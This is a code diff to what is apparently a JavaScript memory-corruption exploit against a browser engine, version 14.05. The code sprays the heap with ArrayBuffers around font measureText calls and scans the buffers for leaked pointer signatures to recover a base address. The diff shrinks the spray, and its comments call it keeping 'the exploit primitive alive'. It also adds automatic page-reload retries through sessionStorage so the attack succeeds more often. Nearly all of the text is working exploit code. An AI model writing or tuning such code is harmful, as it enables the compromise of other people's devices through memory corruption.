@@ -37,8 +37,8 @@ function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
 function swarm(){
-  /* Keep the exploit primitive alive but cap allocations for the 14.05
-     browser memory limit: 4 sizes x 24 buffers instead of 448 buffers. */
+  /* Balanced heap pressure for 14.05: 4 sizes x 24 = 96 buffers.
+     This is kept below the rev98 pressure but above the confirmed miss point. */
   pool=[];
   for(var s=11;s<=14;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=24; for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
   plog("X1408S-SWARM-CAP","n="+pool.length);
@@ -64,9 +64,23 @@ function run(){
 
     var hit=null;
     for(var n=0;n<pool.length&&!hit;n++){ var v=new DataView(pool[n]); for(var i=0;i<8;i++){ var R=88+104*i; if(R+32<=896&&v.getBigUint64(R+8,true)===0x0000000100000001n){ var self=v.getBigUint64(R,true); var acc=v.getBigUint64(R+24,true); hit={ab:pool[n],base:self-BigInt(R+16),acc:acc,n:n}; break; } } }
-    if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
+    if(!hit){
+      plog("X1408S-S1","MISS fired="+fired+" poolLen="+pool.length);
+      try{
+        var s1Att=parseInt(sessionStorage.getItem("x1408s_s1_retry")||"0",10)||0;
+        if(s1Att<2){
+          sessionStorage.setItem("x1408s_s1_retry",""+(s1Att+1));
+          plog("X1408S-S1-RETRY","attempt="+(s1Att+1)+" ms=4000");
+          setTimeout(function(){ location.reload(); },4000);
+        }else{
+          plog("X1408S-S1-STOP","attempts=2");
+        }
+      }catch(e){ plog("X1408S-S1-RETRY-ERR",String(e)); }
+      return;
+    }
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
+    try{ sessionStorage.removeItem("x1408s_s1_retry"); }catch(e){}
     var ctx1=ctx, fam1=fam;
     plog("X1408S-HIT","n="+hit.n+" poolLen="+pool.length);
     try{ var w0=ctx1.measureText("\u03A9").width; plog("X1408S-WARM","w="+w0); }catch(e){ plog("X1408S-WARMERR",String(e)); }
